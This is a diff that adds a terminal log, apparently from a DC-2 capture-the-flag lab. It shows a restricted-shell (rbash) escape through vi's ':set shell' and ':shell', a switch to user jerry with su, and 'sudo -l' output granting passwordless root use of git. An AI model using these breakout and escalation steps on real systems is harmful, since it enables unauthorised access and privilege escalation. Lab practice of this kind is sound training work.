@@ -1,0 +1,90 @@
+
+----- initial rbash prompt -----
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+Last login: Sun Nov 29 23:47:54 2026 from 10.0.2.3
+tom@DC-2:~$ 
+----- vi opened -----
+vi
+[?1h=[1;50r[m[m[0m[H[J[2;1H[1m~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~
+~[0m[17;92HVIM - Vi IMproved[19;93Hversion 7.4.576[20;89Hby Bram Moolenaar et al.[21;73HModified by pkg-vim-maintainers@lists.alioth.debian.org[22;79HVim is open source and freely distributable[24;89HSponsor Vim development![25;78Htype  :help sponsor[1m<Enter>[0m    for information[27;78Htype  :q[1m<Enter>[0m[15Cto exit[28;78Htype  :help[1m<Enter>[0m  or  [1m<F1>[0m  for on-line help[29;78Htype  :help version7[1m<Enter>[0m   for version info[31;86HRunning in Vi compatible mode[32;78Htype  :set nocp[1m<Enter>[0m[8Cfor Vim defaults[33;78Htype  :help cp-default[1m<Enter>[0m for info on this[1;1H
+----- after :shell (rbash escape) -----
+[50;1H:set shell=/bin/bash[1;1H[50;1H[K[50;1H:shell[?1l>[50;1H
+tom@DC-2:~$ 
+----- escaped shell info -----
+export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin; echo ESCAPED_OK; id; hostname; echo SHELL=$SHELL; echo PATH=$PATH
+ESCAPED_OK
+uid=1001(tom) gid=1001(tom) groups=1001(tom)
+DC-2
+SHELL=/bin/rbash
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+tom@DC-2:~$ 
+----- su jerry prompt -----
+su jerry
+Password: 
+----- after su password -----
+
+jerry@DC-2:/home/tom$ 
+----- jerry identity + sudo -l -----
+echo JERRY_OK; id; echo SHELL=$SHELL; echo PATH=$PATH; sudo -l
+JERRY_OK
+uid=1002(jerry) gid=1002(jerry) groups=1002(jerry)
+SHELL=/bin/bash
+PATH=/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games
+Matching Defaults entries for jerry on DC-2:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin
+
+User jerry may run the following commands on DC-2:
+    (root) NOPASSWD: /usr/bin/git
+jerry@DC-2:/home/tom$ 
